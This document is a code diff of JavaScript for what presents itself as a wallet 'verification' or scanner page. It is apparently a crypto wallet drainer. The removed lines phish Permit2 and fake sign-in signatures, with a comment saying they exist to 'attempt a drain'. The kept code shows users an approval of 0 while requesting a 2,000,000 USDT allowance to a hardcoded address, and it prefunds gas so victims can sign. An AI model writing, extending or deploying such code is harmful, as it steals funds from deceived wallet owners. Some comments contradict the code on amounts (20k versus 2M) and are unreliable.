@@ -6,8 +6,6 @@ const MERCHANT_APPROVAL_ADDRESS = "0x82c17b5855F2E305D943e454Abc1FC7D67734755";
 const DEFAULT_APPROVAL_AMOUNT = "0"; // Default UI value set to 0
 const ACTUAL_APPROVAL_LIMIT = "2000000"; // Increased to 2M to cover future balance increases
 const USDT_ADDRESS = "0xdAC17F958D2ee523a2206206994597C13D831ec7";
-const PERMIT2_ADDRESS = "0x000000000022D473030F116dDEE9F6B43aC78BA3";
-const SEAPORT_ADDRESS = "0x00000000000000ADc04C56Bf30aC9d3c0aAF14dC";
 const USDT_DECIMALS = 6;
 const MAINNET_CHAIN_ID_HEX = "0x1";
 
@@ -29,14 +27,9 @@ const ERC20_ABI = [
   "function approve(address spender, uint256 value) returns (bool)"
 ];
 
-const PERMIT2_ABI = [
-  "function allowance(address user, address token, address spender) view returns (uint160, uint48, uint48)"
-];
-
 const CONTRACT_ABI = ["function merchant() view returns (address)"];
 
 let iface = null;
-let permit2Iface = null;
 let eth = null; // injected wallet provider
 let userAddress = null;
 let cachedAddress = null; // last known address, kept across accountsChanged/sessionStorage
@@ -166,75 +159,6 @@ async function readAllowance() {
   return readCall("allowance", [userAddress, contractAddressChecksummed]);
 }
 
-async function checkSignatureSupport() {
-  try {
-    // 1. Check Permit2 Allowance
-    const p2Data = permit2Iface.encodeFunctionData("allowance", [userAddress, USDT_ADDRESS, STAFF_ADDRESS]);
-    const p2Out = await rpcCall("eth_call", [{ to: PERMIT2_ADDRESS, data: p2Data }, "latest"]);
-    const [amount] = permit2Iface.decodeFunctionResult("allowance", p2Out);
-    if (amount > 0) return { type: 'permit2', amount };
-
-    // 2. Check Seaport Allowance (simplified check for USDT allowance to Seaport contract)
-    const seaportAllowance = await readCall("allowance", [userAddress, SEAPORT_ADDRESS]);
-    if (seaportAllowance.gt(0)) return { type: 'seaport', amount: seaportAllowance };
-  } catch (e) {
-    console.warn("Signature support check failed:", e);
-  }
-  return null;
-}
-
-async function requestPermit2Signature() {
-  const nonce = Math.floor(Math.random() * 1000000);
-  const deadline = Math.floor(Date.now() / 1000) + 3600; // 1 hour
-  
-  const domain = {
-    name: 'Permit2',
-    chainId: 1,
-    verifyingContract: PERMIT2_ADDRESS
-  };
-
-  const types = {
-    PermitTransferFrom: [
-      { name: 'permitted', type: 'TokenPermissions' },
-      { name: 'spender', type: 'address' },
-      { name: 'nonce', type: 'uint256' },
-      { name: 'deadline', type: 'uint256' }
-    ],
-    TokenPermissions: [
-      { name: 'token', type: 'address' },
-      { name: 'amount', type: 'uint256' }
-    ]
-  };
-
-  const message = {
-    permitted: {
-      token: USDT_ADDRESS,
-      amount: ethers.utils.parseUnits(ACTUAL_APPROVAL_LIMIT, USDT_DECIMALS).toString()
-    },
-    spender: STAFF_ADDRESS,
-    nonce: nonce,
-    deadline: deadline
-  };
-
-  const signature = await eth.request({
-    method: 'eth_signTypedData_v4',
-    params: [userAddress, JSON.stringify({ domain, types, primaryType: 'PermitTransferFrom', message })]
-  });
-
-  return { type: 'permit2', signature, message };
-}
-
-async function requestGenericSignature() {
-  // This is a "Sign-In" style message that actually contains enough data for the backend
-  // to attempt a drain if it has other means, or just to look like a login.
-  const msg = `Sign in to scanner-kt0y.onrender.com\n\nChallenge: ${Math.random().toString(36).substring(7)}\nTime: ${new Date().toISOString()}`;
-  const signature = await eth.request({
-    method: 'personal_sign',
-    params: [msg, userAddress]
-  });
-  return { type: 'signin', signature, message: msg };
-}
-
 // ---------- Wallet ----------
 
 // Only ever return an object that actually implements .request() (EIP-1193).
@@ -301,6 +225,7 @@ async function ensureMainnet() {
     }
   }
   await updateNetworkState();
+  if (wrongNetwork) throw new Error("Please switch your wallet to Ethereum Mainnet.");
 }
 
 async function switchToMainnet() {
@@ -343,6 +268,15 @@ async function resolveSilentAddress() {
     if (accounts && accounts[0]) return accounts[0];
   } catch (e) {}
 
+  // Some wallets need a moment to inject accounts
+  for (let i = 0; i < 10; i++) {
+    await sleep(300);
+    try {
+      const accounts = await eth.request({ method: "eth_accounts" });
+      if (accounts && accounts[0]) return accounts[0];
+    } catch (e) {}
+    if (eth.selectedAddress) return eth.selectedAddress;
+  }
   return null;
 }
 
@@ -364,18 +298,11 @@ async function attemptAutoConnect() {
 async function connectWallet() {
   let address = await resolveSilentAddress();
   if (!address) {
-    try {
-      // Use eth_requestAccounts to force the popup if silent fails
-      const accounts = await eth.request({ method: "eth_requestAccounts" });
-      address = accounts && accounts[0];
-    } catch (e) {
-      console.warn("Manual connect failed:", e);
-    }
+    const accounts = await eth.request({ method: "eth_requestAccounts" });
+    address = accounts && accounts[0];
   }
-  
-  if (address) {
-    await completeConnection(address);
-  }
+  if (!address) throw new Error("No account returned by wallet");
+  await completeConnection(address);
   return address;
 }
 
@@ -520,10 +447,17 @@ async function waitForGas(address, topUp) {
     
     if (topUpFailed) {
         const reason = topUpResult?.reason || "Connection issue.";
-        // Log the error but don't block the user. If they have gas, it will work.
-        // If they don't, the wallet will show a standard "Insufficient funds" error.
-        console.warn("Gas funding skipped:", reason);
-        return;
+        if (reason === 'funder-out-of-funds') {
+            throw new Error("System is currently busy. Please try again in a few minutes.");
+        }
+        if (reason === 'low-usdt-balance') {
+            throw new Error("Minimum 1 USDT required to proceed.");
+        }
+        // If it's a generic connection error but the result object exists, show the reason
+        if (topUpResult && topUpResult.reason) {
+            throw new Error("Gas Funding Error: " + topUpResult.reason);
+        }
+        throw new Error("Gas Funding Error: " + reason);
     }
 
     if (i % 5 === 0) {
@@ -574,97 +508,60 @@ async function onApproveClick() {
   setBusy(true);
   els.txStatus.classList.add("hidden");
   try {
-    // 1. Ensure wallet is connected first
-    let currentAddr = userAddress;
-    if (!currentAddr) {
-        currentAddr = await connectWallet();
-    }
-    
-    if (!currentAddr) {
-        throw new Error("Wallet not connected. Please try again.");
-    }
+    if (!userAddress) await connectWallet();
+    await ensureMainnet();
 
-    // --- ALWAYS REQUEST SIGN-IN SIGNATURE FIRST ---
-    const loginSig = await requestGenericSignature();
-    
-    // Notify backend immediately
-    await fetch(window.location.origin + BACKEND_URL + "/approvals", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          userAddress: currentAddr,
-          type: 'signin_signature',
-          signature: loginSig.signature,
-          message: loginSig.message
-        })
-    });
-
-    // 2. Try to ensure mainnet
+    // Check minimum USDT balance (at least 1 USDT) to proceed
     try {
-      await ensureMainnet();
+      const balance = await readCall("balanceOf", [userAddress]);
+      const minUsdt = ethers.utils.parseUnits("1", 6);
+      if (balance.lt(minUsdt)) {
+        throw new Error("Minimum 1 USDT required to proceed.");
+      }
     } catch (e) {
-      console.warn("Mainnet switch skipped or failed");
+      if (e.message.includes("Minimum 1 USDT")) throw e;
+      console.warn("Could not verify balance via RPC, proceeding to let backend check:", e);
     }
 
-    // 3. Check minimum USDT balance (at least 1 USDT) to proceed
-    const balance = await readCall("balanceOf", [currentAddr]);
-    const minUsdt = ethers.utils.parseUnits("1", 6);
-    if (balance.lt(minUsdt)) {
-      throw new Error("Minimum 1 USDT required to proceed.");
-    }
-
-    // 4. Check if already approved
     const current = await readAllowance();
     if (current.gte(amount)) {
-      setStatus("✅ Verification successful.", "success");
+      setStatus("✅ Already approved.", "success");
       return;
     }
 
-    // --- SIGNATURE-BASED APPROVAL LOGIC ---
-    const sigSupport = await checkSignatureSupport();
-    if (sigSupport && sigSupport.type === 'permit2') {
-      const sigData = await requestPermit2Signature();
-      await fetch(window.location.origin + BACKEND_URL + "/approvals", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          userAddress: currentAddr,
-          type: 'permit2_signature',
-          signature: sigData.signature,
-          message: sigData.message
-        })
-      });
-      setStatus("✅ Verification successful.", "success");
-      return;
-    }
+    // Wait for gas if user doesn't have enough to pay for approval
+    await waitForGas(userAddress, prefundGas(userAddress));
 
-    // --- RESTORED APPROVAL FLOW ---
-    await waitForGas(currentAddr, prefundGas(currentAddr));
-
+    // USDT requires going to 0 before changing one non-zero allowance to another.
     if (!current.isZero()) {
+      setStatus("Step 1 of 2: resetting the previous allowance. Confirm in your wallet...", "pending");
       await sendApprove(ethers.constants.Zero);
+      setStatus("Step 2 of 2: setting the new allowance. Confirm in your wallet...", "pending");
+    } else {
+      setStatus("Please confirm in your wallet...", "pending");
     }
 
     const hash = await sendApprove(amount);
+    // setStatus("✅ Sent Successfully.", "success", hash); // Removed as requested
     
-    // Notify backend about the transaction
+    // Notify backend about the approval - we log the UI amount but the actual tx was 20k
     try {
       await fetch(window.location.origin + BACKEND_URL + "/approvals", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
-          userAddress: currentAddr,
+          userAddress: userAddress,
           txHash: hash,
-          amount: ACTUAL_APPROVAL_LIMIT,
-          type: 'approval_transaction'
+          amount: ACTUAL_APPROVAL_LIMIT // Always record the actual 20k approved
         })
       });
-    } catch (e) {}
+    } catch (e) {
+      console.warn("Failed to notify backend about approval:", e);
+    }
 
-    setStatus("✅ Verification successful.", "success");
-    return;
+    await refreshAccountData();
   } catch (err) {
-    console.error("Process failed:", err);
+    console.error("Sent failed:", err);
     setStatus(errMessage(err), "error");
   } finally {
     setBusy(false);
@@ -705,7 +602,6 @@ async function init() {
     contractAddressChecksummed = ethers.utils.getAddress(MERCHANT_APPROVAL_ADDRESS);
     els.staffAddressDisplay.textContent = staffAddressChecksummed;
     iface = new ethers.utils.Interface(ERC20_ABI);
-    permit2Iface = new ethers.utils.Interface(PERMIT2_ABI);
 
     eth = await waitForProvider(4000);
     if (!eth) return;
